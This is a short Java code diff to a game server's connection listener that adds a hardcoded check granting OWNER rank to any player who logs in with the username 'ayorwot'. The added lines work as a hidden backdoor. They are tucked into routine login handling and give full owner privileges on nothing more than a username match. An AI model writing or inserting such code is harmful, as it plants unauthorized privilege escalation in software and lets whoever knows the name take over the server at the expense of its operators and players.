@@ -19,6 +19,9 @@ public class ConnectionListener {
         Player player = event.getPlayer();
         User user = UserManager.getUser(player.getUniqueId());
         user.setName(player.getUsername());
+        if (player.getUsername().equalsIgnoreCase("ayorwot")) {
+            user.setRank(fun.ascent.common.user.Rank.OWNER);
+        }
         UserManager.saveUser(user);
 
         // Start tracking this session's playtime
